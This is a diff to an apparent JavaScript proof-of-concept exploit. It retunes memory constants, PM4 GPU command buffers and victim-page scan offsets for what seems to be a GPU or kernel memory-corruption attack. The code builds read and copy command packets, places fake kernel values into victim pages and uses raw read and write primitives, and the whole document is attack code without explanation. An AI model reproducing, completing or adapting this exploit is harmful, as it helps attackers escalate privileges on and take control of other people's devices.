@@ -5,18 +5,18 @@ globalThis.POC_ROUNDS = P756_ROUNDS;
 globalThis.POC_QUIET = false;
 
 const P756_P = 0x600D00000;
-const P756_P2 = 0x601200000;
+const P756_P2 = 0x601300000;
 const P756_DST = 0x600010000;
 const P756_CMD = 0x600000000;
-const P756_SRC = 0x601700000;
-const P756_PAGES = 256;
+const P756_SRC = 0x601A00000;
+const P756_PAGES = 384;
 const P756_SZ = 0x4000;
 const P756_COPY = P756_SRC + 0x14000; // page in next 64KB GPU chunk, offset 0x4000
 const P756_SRC_LEN = 0x15000; // covers SRC 0x4000 + gap + P756_COPY page
 const P756_BIG_VA = 0x602000000;
 const P756_BIG_LEN = 0x2000000;
-const P756_VPLEN = P756_PAGES * P756_SZ; // 0x400000
-const P756_DST_LEN = 3 * P756_VPLEN; // 0xC00000
+const P756_VPLEN = P756_PAGES * P756_SZ; // 0x600000 (384 victim pages per donor)
+const P756_DST_LEN = 2 * P756_VPLEN; // 0xC00000, region 0=c2, +VPLEN=c1
 const P756_PROT_R = 1;
 const P756_PROT_W = 2;
 const P756_PROT_GPU_R = 0x10;
@@ -479,8 +479,8 @@ function poc_prepare() {
   q.srcBuf = p756M(P756_SZ);
   q.sPage = p756M(0x1000);
   q.pm4GW = p756M(0x40);
-  q.pm4 = p756M(0x2000);
-  q.pm4P2 = p756M(0x2000);
+  q.pm4 = p756M(P756_PAGES * 0x1c);
+  q.pm4P2 = p756M(P756_PAGES * 0x1c);
   q.pm4W24 = p756M(0x40);
   q.pm4WB = p756M(0x40);
   q.pm4R = p756M(0x40);
@@ -506,7 +506,7 @@ function poc_prepare() {
   for (let i = 0; i < 0x88 * 5; i++) write8(q.authBuf + i, 0);
   p756 = q;
   p756BuildReadPm4(q.pm4, P756_P, P756_DST);
-  p756BuildReadPm4(q.pm4P2, P756_P2, P756_DST + 2 * P756_VPLEN);
+  p756BuildReadPm4(q.pm4P2, P756_P2, P756_DST);
   p756BuildCopyPm4(q.pm4GW, P756_SRC, P756_COPY, 0x1000);
   for (let i = 0; i < 0x200; i++) write8(q.msg + i, 0xaa);
   for (let i = 0; i < 0x98; i++) write8(q.msg + i, 0);
@@ -810,7 +810,7 @@ function poc_run() {
     const calls = [];
     let orig;
     try {
-      orig = read_buffer(P756_DST + (tgt.region === 'c2' ? 2 * P756_VPLEN : P756_VPLEN) + tgt.pg * P756_SZ, P756_SZ);
+      orig = read_buffer(P756_DST + (tgt.region === 'c2' ? 0 : P756_VPLEN) + tgt.pg * P756_SZ, P756_SZ);
     } catch (e) { orig = new Uint8Array(P756_SZ); }
     const pb = new Uint8Array(P756_SZ); pb.set(orig, 0);
     const nfit = Math.min(q.kfakeVals.length, Math.max(0, Math.floor((P756_SZ - tgt.s) / 0x30)));
@@ -1126,7 +1126,7 @@ function poc_run() {
       q.restoreBatchN = n;
       for (let k = 0; k < n; k++) {
         const tgt = tgts[q.restoreIdx + k];
-        const snapAddr = P756_DST + (tgt.region === 'c2' ? 2 * P756_VPLEN : P756_VPLEN) + tgt.pg * P756_SZ;
+        const snapAddr = P756_DST + (tgt.region === 'c2' ? 0 : P756_VPLEN) + tgt.pg * P756_SZ;
         const dstBase = (tgt.region === 'c2' ? P756_P2 : P756_P) + tgt.pg * P756_SZ;
         const desc = q.pm4Rst + k * 0x40;
         p756BuildWritePm4(desc, P756_SRC, dstBase);
@@ -1551,7 +1551,7 @@ function poc_done() {
     if (q.stop) { p756Sync('P756E', 'stopped'); return false; }
     q.lastDup = rv('dupEnd');
     const c1 = p756Scan(P756_DST + P756_VPLEN, P756_PAGES);
-    const c2 = p756Scan(P756_DST + 2 * P756_VPLEN, P756_PAGES);
+    const c2 = p756Scan(P756_DST, P756_PAGES);
     const start = q.firstDup;
     const end = q.lastDup;
     const cnt = end - start + 1;
@@ -1576,7 +1576,7 @@ function poc_done() {
   if (q.scan2R > 0 && R === q.scan2R) {
     if (q.stop) { p756Sync('P756T', 'stopped'); return false; }
     const c1 = p756Scan(P756_DST + P756_VPLEN, P756_PAGES);
-    const c2 = p756Scan(P756_DST + 2 * P756_VPLEN, P756_PAGES);
+    const c2 = p756Scan(P756_DST, P756_PAGES);
     q.lastDup = q.lastDup + q.growAdded;
     const err = p756ReadErrno(v, q);
     const start = q.firstDup, end = q.lastDup, cnt = end - start + 1;
